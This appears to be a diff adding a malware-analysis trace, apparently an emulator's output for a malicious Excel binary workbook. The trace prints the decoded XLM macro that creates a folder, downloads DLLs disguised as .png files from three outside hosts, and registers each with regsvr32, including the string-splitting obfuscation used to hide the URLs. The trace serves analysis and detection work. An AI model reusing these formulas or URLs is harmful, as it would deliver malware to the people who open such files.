@@ -1,0 +1,25 @@
+DOC:document                                     , Load              , opened Excel binary workbook (.xlsb); container: OPC/OOXML ZIP package
+DOC:document                                     , Load              , XLM workbook loaded; entry point: LKGEEV!D1
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: LKGEEV!D1
+XLM:D7                                           , FullEvaluation    , FORMULA(e,FEE!B14)
+XLM:D7                                           , FullEvaluation    , FORMULA(r,FE!I3)
+XLM:D7                                           , FullEvaluation    , FORMULA("=CALL(""Kernel32"",""CreateDirectoryA"",""JCJ"",""C:\Bduc"",0)",D10)
+WINRT                                            , CallDLL           , kernel32.CreateDirectoryA(lpPathName="C:\Bduc",lpSecurityAttributes=0x0) -> TRUE [FullEvaluation]
+XLM:D7                                           , FullEvaluation    , FORMULA("=CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""h""&""tt""&""ps://groce""&""ry""&""expr""&""ess.n""&""e""&""t/D2A""&""GySOh""&""fNE""&""Z/e""&""ty.p""&""ng"",""C:\Bduc\rvr1.dll"",0,0)",D12)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://groceryexpress.net/D2AGySOhfNEZ/ety.png","C:\Bduc\rvr1.dll",0,0) -> 0 [PartialEvaluation]
+XLM:D7                                           , FullEvaluation    , FORMULA("=EXEC(""regsvr32 C:\Bduc\rvr1.dll"")",D14)
+XLM:D7                                           , FullEvaluation    , FORMULA("=CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""h""&""ttp""&""s://proj""&""evall""&""e.co""&""m.br/u5D""&""qWR""&""qH""&""P/ety.p""&""ng"",""C:\Bduc\rvr2.dll"",0,0)",D16)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://projevalle.com.br/u5DqWRqHP/ety.png","C:\Bduc\rvr2.dll",0,0) -> 0 [PartialEvaluation]
+XLM:D7                                           , FullEvaluation    , FORMULA("=EXEC(""regsvr32 C:\Bduc\rvr2.dll"")",D14)
+XLM:D7                                           , FullEvaluation    , FORMULA("=CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""h""&""ttp""&""s://pi""&""pef""&""lo""&""w.c""&""l/M0m""&""4x0""&""HO1""&""NQ""&""M/e""&""ty.p""&""ng"",""C:\Bduc\rvr3.dll"",0,0)",D20)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://pipeflow.cl/M0m4x0HO1NQM/ety.png","C:\Bduc\rvr3.dll",0,0) -> 0 [PartialEvaluation]
+XLM:D7                                           , FullEvaluation    , FORMULA("=EXEC(""regsvr32 C:\Bduc\rvr3.dll"")",D22)
+XLM:D7                                           , FullEvaluation    , FORMULA("RETURN()",D28)
+XLM:D7                                           , FullEvaluation    , true
+XLM:D10                                          , HostAction        , CALL("Kernel32","CreateDirectoryA","JCJ","C:\Bduc",0)
+XLM:D12                                          , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://groceryexpress.net/D2AGySOhfNEZ/ety.png","C:\Bduc\rvr1.dll",0,0)
+XLM:D14                                          , HostAction        , EXEC("regsvr32 C:\Bduc\rvr2.dll")
+XLM:D16                                          , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://projevalle.com.br/u5DqWRqHP/ety.png","C:\Bduc\rvr2.dll",0,0)
+XLM:D20                                          , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://pipeflow.cl/M0m4x0HO1NQM/ety.png","C:\Bduc\rvr3.dll",0,0)
+XLM:D22                                          , HostAction        , EXEC("regsvr32 C:\Bduc\rvr3.dll")
+XLM:D28                                          , FullEvaluation    , RETURN()
